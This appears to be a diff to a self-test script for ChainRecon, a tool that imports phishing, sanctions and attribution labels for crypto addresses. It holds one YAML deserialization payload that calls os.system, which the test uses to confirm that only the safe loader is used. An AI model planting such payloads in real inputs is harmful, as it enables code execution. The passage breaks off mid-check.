@@ -1411,31 +1411,85 @@ check("a TON label is found whichever spelling the address is written in",
 # ---------------------------------------------------------------- downloaded label lists
 section("31. downloaded lists: ScamSniffer phishing, OFAC; a payment to a listed address")
 from chainrecon import drain as drain31
+from chainrecon.labels import bulk as bulk31
 from pathlib import Path
+from typer.testing import CliRunner
 PHISH, BOTH, SANC = ("0x" + c * 40 for c in "dec")
 class Resp31:
     def __init__(self, text): self.text = text
     def raise_for_status(self): pass
     def json(self): return json.loads(self.text)
 answers31 = {}
-real_get31, real_imported31 = labels.requests.get, labels._IMPORTED
+real_get31, real_imported31, real_db31 = labels.requests.get, labels._IMPORTED, bulk31.DB_PATH
 labels.requests.get = lambda url, timeout=30: (
     (_ for _ in ()).throw(answers31[url]) if isinstance(answers31.get(url), Exception) else Resp31(answers31[url]))
-labels._IMPORTED = Path(tempfile.mkdtemp()) / "imported_labels.json"
-SS_URL, OFAC_URL = (s["url"] for s in labels.SOURCES)
+dir31 = Path(tempfile.mkdtemp())
+labels._IMPORTED = dir31 / "imported_labels.json"
+bulk31.DB_PATH = dir31 / "bulk_labels.sqlite"
+bulk31._reset()
+SS_URL, OFAC_URL = labels.SOURCES[0]["url"], labels.ofac_url("ETH")
+answers31.update({labels.ofac_url(t): "" for t in labels.OFAC_TICKERS})   # other tickers: empty
+TP_URL = next(s for s in labels.SOURCES if s["format"] == "tagpacks")["url"]
+answers31[TP_URL] = labels.requests.ConnectionError("not in this section")
+EL_URL = next(s for s in labels.SOURCES if s["format"] == "eth-labels-csv")["url"]
+answers31[EL_URL] = labels.requests.ConnectionError("not in this section")
+WA_URL = next(s for s in labels.SOURCES if s["format"] == "wallet-attribution-csv")["url"]
+answers31[WA_URL] = labels.requests.ConnectionError("not in this section")
+RW_URL = next(s for s in labels.SOURCES if s["format"] == "ransomwhere-json")["url"]
+answers31[RW_URL] = labels.requests.ConnectionError("not in this section")
+OLD_PHISH = "0x" + "ab" * 20
 try:
-    # an older version's file: an OFAC entry with no source and no list name
-    labels._IMPORTED.write_text(json.dumps({"0x" + "f" * 40: {"name": "OFAC SDN (sanctioned)", "type": "sanctioned"}}))
+    # an older version's file: a sourced ScamSniffer entry, an OFAC entry with
+    # no source and no list name, and one from a list this version does not know
+    labels._IMPORTED.write_text(json.dumps({
+        OLD_PHISH: {"name": "Phishing (ScamSniffer blacklist)", "type": "scam",
+                    "source": "ScamSniffer phishing address blacklist, downloaded 2026-01-02",
+                    "source_kind": "research", "list": labels.SOURCES[0]["name"]},
+        "0x" + "f" * 40: {"name": "OFAC SDN (sanctioned)", "type": "sanctioned"},
+        "0x" + "cd" * 20: {"name": "Some old list", "type": "scam", "source": "an old list",
+                           "source_kind": "community", "list": "Old list"}}))
+    labels._KNOWN.clear()
+    old31 = labels.lookup(OLD_PHISH)
+    check("an older version's imported_labels.json is migrated into the database once",
+          not labels._IMPORTED.exists() and labels._IMPORTED.with_name("imported_labels.json.migrated").exists()
+          and old31 is not None and old31["type"] == "scam" and old31["dataset"] == "scamsniffer"
+          and old31["added"] == "2026-01-02" and old31["licence"] == "GPL-3.0", str(old31))
+    legacy31 = labels.lookup("0x" + "cd" * 20)
+    check("an entry from an unknown list keeps its own source as upstream",
+          legacy31 is not None and legacy31["dataset"] == labels.LEGACY_DATASET
+          and legacy31["upstream"] == "an old list" and legacy31["strength"] == 1, str(legacy31))
+    check("a migrated OFAC entry without a list name joins the OFAC dataset",
+          labels.type_of("0x" + "f" * 40) == "sanctioned"
+          and labels.lookup("0x" + "f" * 40)["dataset"] == "ofac-0xb10c")
     answers31.update({SS_URL: json.dumps([PHISH, BOTH, "not-an-address"]), OFAC_URL: f"# list\n{BOTH}\n{SANC}\n"})
-    res31 = dict((n, c) for n, c, e in labels.update())
+    res31 = dict((n, c) for n, c, e, _ in labels.update())
     labels._KNOWN.clear()
     check("ScamSniffer's JSON list and OFAC's text list are both read",
-          list(res31.values()) == [2, 2], str(res31))
+          list(res31.values())[:2] == [2, 2], str(res31))
     check("a phishing address is labelled as such, with its source",
           labels.type_of(PHISH) == "scam" and "ScamSniffer" in labels.lookup(PHISH)["source"])
     check("where both lists name an address, the sanctions label wins", labels.type_of(BOTH) == "sanctioned")
     check("an older version's unsourced entry is replaced, not left behind",
           labels.lookup("0x" + "f" * 40) is None)
+    rows31 = bulk31.imported_rows(BOTH)
+    check("one address can hold two datasets, each with its provenance",
+          [(r["dataset"], r["licence"], r["strength"], r["kind"]) for r in rows31]
+          == [("ofac-0xb10c", "MIT; US-Gov public record", 3, "attribution"),
+              ("scamsniffer", "GPL-3.0", 2, "attribution")]
+          and all(r["imported_at"] for r in rows31)
+          and rows31[0]["upstream"] == "US Treasury OFAC SDN list" and rows31[1]["upstream"] == "",
+          str(rows31)[:300])
+    import chainrecon.cli as cli31
+    run31 = CliRunner()
+    out_phish31 = run31.invoke(cli31.app, ["label", PHISH]).output
+    out_sanc31 = run31.invoke(cli31.app, ["label", SANC]).output
+    check("ScamSniffer and OFAC ETH labels still answer `chainrecon label`",
+          "Phishing (ScamSniffer blacklist)" in out_phish31 and "risk: 85/100" in out_phish31
+          and "OFAC SDN (sanctioned)" in out_sanc31 and "risk: 100/100" in out_sanc31,
+          out_phish31 + out_sanc31)
+    ev31 = audit.evidence(PHISH)
+    check("labels why explains an imported label",
+          ev31["known"] and ev31["strength"] == 2 and "ScamSniffer" in ev31["source"], str(ev31)[:200])
     # ScamSniffer takes PHISH off its list; OFAC is unreachable this time
     answers31.update({SS_URL: json.dumps([BOTH]), OFAC_URL: labels.requests.ConnectionError("down")})
     labels.update()
@@ -1458,8 +1512,1018 @@ try:
           [(f["address"], f["type"], f["amounts"]) for f in flagged31] == [(PHISH, "scam", {"WETH": 0.1})],
           str(flagged31))
 finally:
-    labels.requests.get, labels._IMPORTED = real_get31, real_imported31
+    labels.requests.get, labels._IMPORTED, bulk31.DB_PATH = real_get31, real_imported31, real_db31
+    bulk31._reset()
     labels._KNOWN.clear()
+
+# ---------------------------------------------------------------- lookup priority
+section("38. which label is shown when several sources know an address")
+import sqlite3 as sqlite38
+dir38 = Path(tempfile.mkdtemp())
+real_imported38, real_db38, real_ts38 = labels._IMPORTED, bulk31.DB_PATH, labels.tronscan.lookup
+labels._IMPORTED = dir38 / "imported_labels.json"
+bulk31.DB_PATH = dir38 / "bulk_labels.sqlite"
+bulk31._reset()
+# one fixture dataset per tier and strength: name, source kind, strength, kind, type
+FIX38 = {"fx-official": ("Official", "official-list", 3, "attribution", "sanctioned"),
+         "fx-self": ("Self", "self-published", 3, "attribution", "exchange"),
+         "fx-research": ("Research", "research", 2, "attribution", "scam"),
+         "fx-community": ("Community", "community", 1, "attribution", "scam"),
+         "fx-heur": ("Heuristic", "", 0, "heuristic", "mixer")}
+(ALL38, SELF38, OKX38, R2_38, C1_38, H0_38, HP38, P1_38, KN38) = ("0x" + c * 40 for c in "123456789")
+HT38 = "T" + "R" * 33
+HOLD38 = {"fx-official": [ALL38, KN38],
+          "fx-self": [ALL38, SELF38],
+          "fx-research": [ALL38, SELF38, OKX38, R2_38],
+          "fx-community": [ALL38, OKX38, R2_38, C1_38, P1_38],
+          "fx-heur": [ALL38, C1_38, H0_38, HP38, HT38]}
+try:
+    for ds38, (name38, sk38, st38, kind38, typ38) in FIX38.items():
+        bulk31.replace_dataset(
+            {"dataset": ds38, "title": name38, "source": f"{name38} fixture", "source_kind": sk38,
+             "url": "", "licence": "test", "imported_at": "2026-11-16"},
+            [{"key": a, "chain": "", "name": name38, "type": typ38, "category": "",
+              "upstream": "", "licence": "test", "imported_at": "2026-11-16", "lastmod": "",
+              "confidence": "", "strength": st38, "kind": kind38, "actor": ""}
+             for a in HOLD38[ds38]])
+    c38 = sqlite38.connect(bulk31.DB_PATH)
+    with c38:                                      # OKX's signed set, as import_okx stores it
+        c38.executemany("INSERT INTO labels VALUES (?, 'eth', 'okx')", [(ALL38,), (SELF38,), (OKX38,)])
+        c38.execute("INSERT INTO sets VALUES ('okx', 'OKX deposit address', 'exchange', 'deposit', "
+                    "'OKX fixture', 'self-published', '2026-09-08', '', 3, 0)")
+    c38.close()
+    bulk31._reset()
+    labels._KNOWN.clear()
+    labels._load()
+    labels._KNOWN[KN38] = {"name": "Curated", "type": "exchange", "source": "known.json fixture",
+                           "source_kind": "research"}
+    labels._PARTIAL[:] = [{"prefix": HP38[:10], "suffix": HP38[-4:], "name": "Partial", "type": "scam"},
+                          {"prefix": P1_38[:10], "suffix": P1_38[-4:], "name": "Partial", "type": "scam"}]
+    labels.tronscan.lookup = lambda a: ({"name": "Explorer tag", "type": "service",
+                                         "source": "Tronscan fixture"} if a == HT38 else None)
+    shown38 = {a: labels.label_of(a) for a in
+               (ALL38, SELF38, OKX38, R2_38, C1_38, H0_38, HP38, P1_38, KN38, HT38)}
+    check("known.json wins over an official list", shown38[KN38] == "Curated", str(shown38))
+    check("an official list wins over every other source", shown38[ALL38] == "Official", str(shown38))
+    check("a self-published set wins over OKX and over research",
+          shown38[SELF38] == "Self", str(shown38))
+    check("OKX's signed set wins over other attribution of any strength",
+          shown38[OKX38] == "OKX deposit address", str(shown38))
+    check("among other attribution the stronger source wins", shown38[R2_38] == "Research", str(shown38))
+    check("a strength-1 label is shown when nothing stronger knows the address",
+          shown38[C1_38] == "Community" and labels.lookup(C1_38)["strength"] == 1, str(shown38))
+    check("an exact strength-1 label wins over a partial match", shown38[P1_38] == "Community", str(shown38))
+    check("a heuristic row is never shown as the label",
+          shown38[H0_38] == "" and labels.type_of(H0_38) == "unknown"
+          and not audit.evidence(H0_38)["known"], str(shown38))
+    check("behind a heuristic row, a partial match and an explorer tag are still shown",
+          shown38[HP38] == "Partial" and shown38[HT38] == "Explorer tag", str(shown38))
+    check("labels why explains the label that is shown",
+          [audit.evidence(a)["name"] for a in (ALL38, SELF38, OKX38, R2_38)]
+          == ["Official", "Self", "OKX deposit address", "Research"])
+finally:
+    labels._IMPORTED, bulk31.DB_PATH, labels.tronscan.lookup = real_imported38, real_db38, real_ts38
+    bulk31._reset()
+    labels._KNOWN.clear()
+
+# ---------------------------------------------------------------- OFAC, every ticker
+section("39. OFAC: every ticker, addresses on chains ChainRecon traces")
+import chainrecon.cli as cli39
+dir39 = Path(tempfile.mkdtemp())
+real_get39, real_imported39, real_db39 = labels.requests.get, labels._IMPORTED, bulk31.DB_PATH
+labels._IMPORTED = dir39 / "imported_labels.json"
+bulk31.DB_PATH = dir39 / "bulk_labels.sqlite"
+bulk31._reset()
+# real entries from the 0xB10C lists (US-Gov public record), one per shape
+BTC39, ETH39, TRX39 = ("123WBUDmSJv4GctdVEz6Qq6z8nXSKrJ4KX", "0x175d44451403Edf28469dF03A9280c1197ADb92c",
+                       "TA3rH2A7iHnm6pKH8gr9cK1EZnShnmZdFg")
+USDT_E39, USDT_T39, USDT_O39 = ("0x19aa5fe80d33a56d56c78e82ea5e50e5d80b4dff", "TA3941uFAvmVibSkQ6fMJXxmaSNovX86mz",
+                                "16iWn2J1McqjToYLHSsAyS6En3QA8YQ91H")
+LTC39, SOL39 = "LNf2JDiuunBz7GMDKFYHN4rq5meXWxiwfb", "42RLPACwZPx3vYYmxSueqsogfynBDqXK298EDsNoyoHi"
+XMR39 = ["44dZUJ7w1T3fKAvFW8XyXUVoAGSbFvXef2wcbnsjNKGWYorpLJBjth5VKSFhLGkpYKJb2J341tdZHBnbpv72WL7e8zuxfR2",
+         "45ezvPejNsKYntjhyyeb7fbfzi1sxYQozc5Ffseh8jPGW4JZQQVXykNTfK5uGFiij7Hp3qPv3T5HCR7F3Fnmz2mzE1aKQwo"]
+MIS39 = "TUCsTq7TofTCJRRoHk6RvhMoS2mJLm5Yzq"       # a Tron address filed under XBT in the SDN
+BADBTC39 = BTC39[:-1] + ("Y" if BTC39[-1] != "Y" else "Z")     # checksum broken
+answers39 = {labels.ofac_url(t): "" for t in labels.OFAC_TICKERS}
+answers39.update({
+    labels.SOURCES[0]["url"]: "[]",
+    labels.ofac_url("XBT"): f"{BTC39}\n{BADBTC39}\n{MIS39}\n",
+    labels.ofac_url("ETH"): f"{ETH39}\n",
+    labels.ofac_url("TRX"): f"{TRX39}\n",
+    labels.ofac_url("USDT"): f"{ETH39}\n{USDT_E39}\n{USDT_O39}\n{USDT_T39}\n",
+    labels.ofac_url("LTC"): f"{LTC39}\n", labels.ofac_url("SOL"): f"{SOL39}\n",
+    labels.ofac_url("XMR"): "\n".join(XMR39) + "\n",
+    labels.ofac_url("ZEC"): labels.requests.ConnectionError("down"),
+    TP_URL: labels.requests.ConnectionError("not in this section"),
+    EL_URL: labels.requests.ConnectionError("not in this section"),
+    WA_URL: labels.requests.ConnectionError("not in this section"),
+    RW_URL: labels.requests.ConnectionError("not in this section"),
+})
+labels.requests.get = lambda url, timeout=30: (
+    (_ for _ in ()).throw(answers39[url]) if isinstance(answers39.get(url), Exception) else Resp31(answers39[url]))
+try:
+    res39 = {n: (c, e, note) for n, c, e, note in labels.update()}
+    ofac39 = res39[labels.SOURCES[1]["name"]]
+    labels._KNOWN.clear()
+    chain39 = {a: (labels.lookup(a) or {}).get("chain") for a in
+               (BTC39, ETH39, TRX39, USDT_E39, USDT_T39, USDT_O39, LTC39, SOL39)}
+    check("every ticker is read: BTC, ETH, TRX, USDT, LTC and SOL addresses are stored",
+          ofac39[0] == 9 and ofac39[1] is None, str(ofac39))
+    check("an address filed under the wrong ticker is kept with the chain it validates for",
+          (labels.lookup(MIS39) or {}).get("chain") == "tron"
+          and "kept 1 listed under another ticker's name" in ofac39[2], ofac39[2])
+    check("each address gets the chain it validates for; USDT mixes 0x, T… and Omni (BTC)",
+          chain39 == {BTC39: "btc", ETH39: "eth", TRX39: "tron", USDT_E39: "eth", USDT_T39: "tron",
+                      USDT_O39: "btc", LTC39: "ltc", SOL39: "sol"}, str(chain39))
+    check("XMR addresses are counted and skipped, not stored",
+          "skipped 2 on chains ChainRecon does not trace (XMR 2)" in ofac39[2]
+          and all(labels.lookup(a) is None for a in XMR39), ofac39[2])
+    check("an address with a broken checksum is counted and skipped",
+          "skipped 1 that are not valid addresses" in ofac39[2] and labels.lookup(BADBTC39) is None, ofac39[2])
+    check("a skipped ticker that cannot be fetched is only mentioned", "could not count ZEC" in ofac39[2],
+          ofac39[2])
+    check("a Tron and a Bitcoin address on the list are sanctioned, with OFAC as source",
+          labels.type_of(TRX39) == "sanctioned" and labels.type_of(BTC39) == "sanctioned"
+          and labels.lookup(TRX39)["dataset"] == "ofac-0xb10c"
+          and labels.lookup(TRX39)["upstream"] == "US Treasury OFAC SDN list")
+    run39 = CliRunner().invoke(cli39.app, ["update-labels"])
+    check("update-labels prints the count and what was skipped",
+          "9 addresses" in run39.output and "XMR 2" in run39.output, run39.output)
+    out39 = CliRunner().invoke(cli39.app, ["label", USDT_T39]).output
+    check("`chainrecon label` answers for a sanctioned Tron USDT address",
+          "OFAC SDN (sanctioned)" in out39 and "risk: 100/100" in out39, out39)
+    # TRX cannot be fetched: the whole list keeps its previous copy, ETH included
+    answers39[labels.ofac_url("TRX")] = labels.requests.ConnectionError("down")
+    answers39[labels.ofac_url("ETH")] = ""
+    res39b = {n: (c, e) for n, c, e, _ in labels.update()}
+    labels._KNOWN.clear()
+    check("a traced ticker that cannot be fetched keeps the previous copy of every ticker",
+          "TRX" in (res39b[labels.SOURCES[1]["name"]][1] or "")
+          and labels.type_of(ETH39) == "sanctioned" and labels.type_of(TRX39) == "sanctioned",
+          str(res39b))
+    # an older version's entry under the old OFAC list name joins the OFAC dataset
+    labels._IMPORTED.write_text(json.dumps({"0x" + "e1" * 20: {
+        "name": "OFAC SDN (sanctioned)", "type": "sanctioned",
+        "source": "OFAC, downloaded 2026-01-03", "list": "OFAC SDN — sanctioned ETH addresses"}}))
+    bulk31.DB_PATH = dir39 / "fresh.sqlite"
+    bulk31._reset()
+    labels.migrate()
+    check("an old file's entry under the former OFAC list name is migrated into ofac-0xb10c",
+          (bulk31.lookup_imported("0x" + "e1" * 20) or {}).get("dataset") == "ofac-0xb10c")
+finally:
+    labels.requests.get, labels._IMPORTED, bulk31.DB_PATH = real_get39, real_imported39, real_db39
+    bulk31._reset()
+    labels._KNOWN.clear()
+
+# ---------------------------------------------------------------- GraphSense TagPacks
+section("40. GraphSense TagPacks: per-tag provenance, confidence → strength, PyYAML optional")
+import io
+import zipfile as zip40
+dir40 = Path(tempfile.mkdtemp())
+real_get40, real_imported40, real_db40 = labels.requests.get, labels._IMPORTED, bulk31.DB_PATH
+labels._IMPORTED = dir40 / "imported_labels.json"
+bulk31.DB_PATH = dir40 / "bulk_labels.sqlite"
+bulk31._reset()
+TP40 = next(s for s in labels.SOURCES if s["format"] == "tagpacks")
+# real addresses (valid checksums); what the fixture packs say about them is invented
+ARCH40, BMEX40 = "1Archive1n2C579dMsAu3iC6tWzuQJz8dN", "3BMEXbSSrK2K7cRgqxrtqUWfxowBBrW1BE"
+CJ40, PH40, WEAK40, NOCONF40 = ("bc1qnfu52l5vgg0gf2hw98epfvupveepnq7tg5l75h", "0x" + "4c" * 20,
+                                "0x" + "5d" * 20, "0x" + "6e" * 20)
+HEUR40, FROZEN40, SANC40 = "0x" + "7f" * 20, "0x" + "8a" * 20, "TA3rH2A7iHnm6pKH8gr9cK1EZnShnmZdFg"
+XMR40 = "44dZUJ7w1T3fKAvFW8XyXUVoAGSbFvXef2wcbnsjNKGWYorpLJBjth5VKSFhLGkpYKJb2J341tdZHBnbpv72WL7e8zuxfR2"
+PACKS40 = {
+    # header-level fields, inherited by every tag; one tag overrides some of them
+    "header.yaml": f"""title: Fixture reserve wallets
+creator: selftest
+confidence: service_data
+category: exchange
+currency: BTC
+label: fixture exchange reserve
+source: https://example.org/por
+lastmod: 2022-11-16
+actor: fixturex
+is_cluster_definer: true
+tags:
+- address: {BMEX40}
+- address: {ARCH40}
+  label: Internet Archive
+  category: organization
+  confidence: ownership
+  source: https://archive.org/donate/cryptocurrency/
+  lastmod: 2024-01-02
+""",
+    # tag-level fields only
+    "tags/tag-level.yaml": f"""title: Fixture tag-level pack
+creator: selftest
+tags:
+- address: '{PH40}'
+  currency: ETH
+  label: fake-wallet.example
+  source: https://example.org/scamdb
+  abuse: phishing
+  confidence: forensic
+- address: '{WEAK40}'
+  currency: ETH
+  label: weak crawl
+  source: https://example.org/crawl
+  abuse: scam
+  confidence: web_crawl
+- address: '{HEUR40}'
+  currency: ETH
+  label: heuristic guess
+  source: https://example.org/guess
+  category: exchange
+  confidence: heuristic
+- address: '{NOCONF40}'
+  currency: ETH
+  label: no confidence given
+  source: https://example.org/none
+  abuse: phishing
+- address: {CJ40}
+  currency: BTC
+  label: Samourai Wallet
+  source: https://example.org/coinjoins
+  category: coinjoin
+  confidence: forensic
+- address: '{FROZEN40}'
+  currency: ETH
+  label: USDT_blacklisted
+  source: https://example.org/frozen
+  category: black_list
+  confidence: ledger_immanent
+- address: {XMR40}
+  currency: XMR
+  label: monero
+  source: https://example.org/xmr
+  confidence: authority_data
+- address: '0xnot-an-address'
+  currency: ETH
+  label: broken
+  source: https://example.org/broken
+  confidence: forensic
+""",
+    # aidecisions_ofac-style: the SDN entity's name, no address of its own type
+    "aidecisions_ofac.yaml": f"""title: OFAC SDN crypto addresses (fixture)
+creator: selftest
+confidence: authority_data
+lastmod: '2026-09-14'
+tags:
+- address: {SANC40}
+  currency: TRX
+  label: FIXTURE SANCTIONED ENTITY
+  source: https://www.treasury.gov/ofac/downloads/sdn.csv
+  category: sanction
+""",
+    "broken.yaml": "title: [unclosed\ntags: {",
+}
+EVIL40 = "title: !!python/object/apply:os.system ['echo pwned']\ntags: []\n"
+
+
+def zip40_of(packs):
+    buf = io.BytesIO()
+    with zip40.ZipFile(buf, "w") as z:
+        z.writestr("graphsense-tagpacks-master/README.md", "readme")
+        z.writestr("graphsense-tagpacks-master/actors/graphsense.actorpack.yaml", "actors: []")
+        for n, text in packs.items():
+            z.writestr(f"graphsense-tagpacks-master/packs/{n}", text)
+    return buf.getvalue()
+
+
+class Resp40:
+    def __init__(self, body):
+        self.content = body if isinstance(body, bytes) else body.encode()
+        self.text = self.content.decode("utf-8", "replace")
+    def raise_for_status(self): pass
+    def json(self): return json.loads(self.text)
+
+
+answers40 = {labels.ofac_url(t): "" for t in labels.OFAC_TICKERS}
+answers40.update({labels.SOURCES[0]["url"]: "[]", labels.ofac_url("TRX"): f"{SANC40}\n",
+                  TP40["url"]: zip40_of(PACKS40),
+                  EL_URL: labels.requests.ConnectionError("not in this section"),
+                  WA_URL: labels.requests.ConnectionError("not in this section"),
+                  RW_URL: labels.requests.ConnectionError("not in this section")})
+asked40 = []
+
+
+def get40(url, timeout=30):
+    asked40.append(url)
+    a = answers40[url]
+    if isinstance(a, Exception):
+        raise a
+    return Resp40(a)
+
+
+labels.requests.get = get40
+try:
+    if labels._yaml() is None:
+        check("PyYAML is installed for the TagPack checks (pip install -e \".[labels]\")", False)
+    else:
+        res40 = {n: (c, e, note) for n, c, e, note in labels.update()}
+        gs40 = res40[TP40["name"]]
+        labels._KNOWN.clear()
+        rows40 = {r["key"]: r for a in (BMEX40, ARCH40, PH40, WEAK40, HEUR40, NOCONF40, CJ40, SANC40)
+                  for r in bulk31.imported_rows(a) if r["dataset"] == "graphsense-tagpacks"}
+        check("the TagPacks are read from the archive and stored as one dataset",
+              gs40[1] is None and gs40[0] == 8 and "4 packs" in gs40[2], str(gs40))
+        bm40 = rows40.get(BMEX40.lower(), {})
+        check("a tag inherits the pack header: label, category, source, confidence, actor, lastmod",
+              (bm40.get("name"), bm40.get("type"), bm40.get("category"), bm40.get("upstream"),
+               bm40.get("confidence"), bm40.get("strength"), bm40.get("kind"), bm40.get("actor"),
+               bm40.get("lastmod"), bm40.get("chain"), bm40.get("licence"))
+              == ("fixture exchange reserve", "exchange", "exchange", "https://example.org/por",
+                  "service_data", 2, "attribution", "fixturex", "2022-11-16", "btc", "MIT"), str(bm40))
+        ar40 = rows40.get(ARCH40.lower(), {})
+        check("a tag's own fields override the header's",
+              (ar40.get("name"), ar40.get("type"), ar40.get("confidence"), ar40.get("strength"),
+               ar40.get("upstream"), ar40.get("lastmod"))
+              == ("Internet Archive", "service", "ownership", 3,
+                  "https://archive.org/donate/cryptocurrency/", "2024-01-02"), str(ar40))
+        check("abuse maps to a type; forensic → strength 2, web_crawl → strength 1",
+              labels.type_of(PH40) == "scam" and labels.lookup(PH40)["strength"] == 2
+              and labels.lookup(PH40)["upstream"] == "https://example.org/scamdb"
+              and labels.lookup(WEAK40)["strength"] == 1 and labels.lookup(WEAK40)["confidence"] == "web_crawl")
+        check("a `heuristic` tag is stored as heuristic and never shown as the label",
+              rows40[HEUR40]["kind"] == "heuristic" and rows40[HEUR40]["strength"] == 0
+              and labels.lookup(HEUR40) is None and labels.type_of(HEUR40) == "unknown")
+        check("a tag with no confidence counts as unknown: heuristic, not shown",
+              rows40[NOCONF40]["kind"] == "heuristic" and labels.lookup(NOCONF40) is None)
+        check("a CoinJoin participant is heuristic whatever its confidence, never a mixer label",
+              rows40[CJ40.lower()]["kind"] == "heuristic" and labels.type_of(CJ40) == "unknown")
+        check("a stablecoin-blacklist tag, an XMR tag and an invalid address are counted and skipped",
+              not bulk31.imported_rows(FROZEN40) and not bulk31.imported_rows(XMR40)
+              and "skipped 1 stablecoin-blacklist" in gs40[2]
+              and "(XMR 1)" in gs40[2] and "skipped 1 that are not valid addresses" in gs40[2], gs40[2])
+        check("a pack that is not valid YAML is named, the rest are imported",
+              "could not read 1 packs (broken.yaml)" in gs40[2], gs40[2])
+        evil40 = labels._tagpack_rows({"evil.yaml": EVIL40}, TP40, "2026-11-16", labels._yaml())
+        check("only the safe loader is used: a !!python/object pack is unreadable, not executed",
+              evil40 == ([], "could not read 1 packs (evil.yaml)"), str(evil40))
+        sanc40 = labels.lookup(SANC40)
+        check("an OFAC-listed address gets the SDN entity name from the aidecisions_ofac pack",
+              sanc40["type"] == "sanctioned" and sanc40["dataset"] == "ofac-0xb10c"
+              and sanc40["name"] == "OFAC SDN (sanctioned): FIXTURE SANCTIONED ENTITY"
+              and "entity name from graphsense-tagpacks" in sanc40["source"], str(sanc40))
+        check("a sanctions tag alone never makes an address sanctioned",
+              rows40[SANC40.lower()]["type"] == "unknown" and rows40[SANC40.lower()]["category"] == "sanction")
+        run40 = " ".join(CliRunner().invoke(cli39.app, ["update-labels"]).output.split())
+        check("update-labels prints the TagPack count and what was skipped",
+              "GraphSense" in run40 and "8 addresses" in run40
+              and "3 stored as heuristic" in run40, run40)
+        out40 = CliRunner().invoke(cli39.app, ["label", PH40]).output
+        check("`chainrecon label` answers for a GraphSense address", "fake-wallet.example" in out40, out40)
+        # a failed download keeps the previous copy
+        answers40[TP40["url"]] = labels.requests.ConnectionError("down")
+        err40 = {n: e for n, _, e, _ in labels.update()}[TP40["name"]]
+        labels._KNOWN.clear()
+        check("a failed TagPack download keeps the previous copy",
+              "kept the previous copy" in (err40 or "") and labels.type_of(PH40) == "scam", str(err40))
+        # without PyYAML: nothing is downloaded, the user is told how to enable it
+        answers40[TP40["url"]] = zip40_of({})
+        saved_yaml40 = sys.modules.get("yaml")
+        sys.modules["yaml"] = None
+        try:
+            asked40.clear()
+            noyaml40 = {n: (c, e) for n, c, e, _ in labels.update()}[TP40["name"]]
+            run40b = CliRunner().invoke(cli39.app, ["update-labels"])
+        finally:
+            if saved_yaml40 is not None:
+                sys.modules["yaml"] = saved_yaml40
+            else:
+                sys.modules.pop("yaml", None)
+        labels._KNOWN.clear()
+        check("without PyYAML, GraphSense is skipped with how to enable it, and not downloaded",
+              noyaml40[0] == 0 and "PyYAML is not installed" in (noyaml40[1] or "")
+              and ".[labels]" in noyaml40[1] and TP40["url"] not in asked40, str(noyaml40))
+        check("without PyYAML, the other lists still update and the previous TagPacks stay",
+              labels.type_of(SANC40) == "sanctioned" and labels.type_of(PH40) == "scam"
+              and "PyYAML" in run40b.output, run40b.output)
+finally:
+    labels.requests.get, labels._IMPORTED, bulk31.DB_PATH = real_get40, real_imported40, real_db40
+    bulk31._reset()
+    labels._KNOWN.clear()
+
+# ---------------------------------------------------------------- eth-labels
+section("41. eth-labels: EVM account labels from Etherscan-family label clouds, weak")
+dir41 = Path(tempfile.mkdtemp())
+real_get41, real_imported41, real_db41 = labels.requests.get, labels._IMPORTED, bulk31.DB_PATH
+labels._IMPORTED = dir41 / "imported_labels.json"
+bulk31.DB_PATH = dir41 / "bulk_labels.sqlite"
+bulk31._reset()
+EL41 = next(s for s in labels.SOURCES if s["format"] == "eth-labels-csv")
+# what the fixture says about these addresses is invented
+PH41, MULTI41, CB41, AVAX41, TC41, BYB41, SS41 = ("0x" + h * 20 for h in
+                                                  ("a1", "b2", "c3", "d4", "e5", "f6", "17"))
+CSV41 = f"""address,chainId,label,nameTag
+"{PH41}",1,"phish-hack","Fake_Phishing1"
+"{MULTI41}",1,"token-contract","Fixture Token"
+"{MULTI41}",56,"phish-hack","Fake_Phishing9"
+"{CB41}",8453,"exchange","null"
+"{CB41}",8453,"coinbase","Coinbase 1"
+"{AVAX41}",43114,"exchange","Avalanche Exchange"
+"0x1985EA6E...2Fdb25c87",1,"phish-hack","Truncated"
+"{TC41}",1,"ofac-sanctions-lists","Tornado.Cash: 100 ETH"
+"{TC41}",1,"tornado-cash","Tornado.Cash: 100 ETH"
+"{BYB41}",1,"bybit-exploit","Bybit Exploiter 7"
+"{SS41}",1,"exchange","Fixture Exchange 2"
+"""
+answers41 = {labels.ofac_url(t): "" for t in labels.OFAC_TICKERS}
+answers41.update({labels.SOURCES[0]["url"]: f'["{SS41}"]',
+                  TP_URL: labels.requests.ConnectionError("not in this section"),
+                  WA_URL: labels.requests.ConnectionError("not in this section"),
+                  RW_URL: labels.requests.ConnectionError("not in this section"),
+                  EL41["url"]: CSV41})
+labels.requests.get = lambda url, timeout=30: (
+    (_ for _ in ()).throw(answers41[url]) if isinstance(answers41.get(url), Exception) else Resp31(answers41[url]))
+try:
+    res41 = {n: (c, e, note) for n, c, e, note in labels.update(etherscan_derived=True)}[EL41["name"]]
+    labels._KNOWN.clear()
+    check("eth-labels is stored as its own dataset; untraced chains and invalid rows are counted",
+          res41[1] is None and res41[0] == 6 and "(avalanche 1)" in res41[2]
+          and "skipped 1 that are not valid addresses" in res41[2], str(res41))
+    ph41 = labels.lookup(PH41) or {}
+    check("a row keeps chainId → chain, strength 1, upstream naming the explorer's label cloud",
+          (ph41.get("name"), ph41.get("type"), ph41.get("chain"), ph41.get("dataset"),
+           ph41.get("strength"), ph41.get("kind"), ph41.get("upstream"), ph41.get("category"))
+          == ("Fake_Phishing1", "scam", "eth", "eth-labels", 1, "attribution",
+              "Etherscan-family label cloud (etherscan.io)", "phish-hack"), str(ph41))
+    multi41 = labels.lookup(MULTI41) or {}
+    check("an address on two chains keeps the riskier chain's tag and that chain's slugs",
+          (multi41.get("chain"), multi41.get("type"), multi41.get("name"), multi41.get("category"))
+          == ("bsc", "scam", "Fake_Phishing9", "phish-hack"), str(multi41))
+    cb41 = labels.lookup(CB41) or {}
+    check("a 'null' name tag falls back to another tag of the address",
+          (cb41.get("chain"), cb41.get("type"), cb41.get("name"))
+          == ("base", "exchange", "Coinbase 1"), str(cb41))
+    check("an address only on a chain ChainRecon does not trace is not stored",
+          not bulk31.imported_rows(AVAX41))
+    check("an OFAC slug never makes an address sanctioned; Tornado Cash stays mixer",
+          labels.type_of(TC41) == "mixer" and "ofac-sanctions-lists" in labels.lookup(TC41)["category"])
+    check("an '<name>-exploit' slug is a scam label", labels.type_of(BYB41) == "scam")
+    check("a stronger source wins over eth-labels: ScamSniffer's phishing label is shown",
+          labels.lookup(SS41)["dataset"] == "scamsniffer"
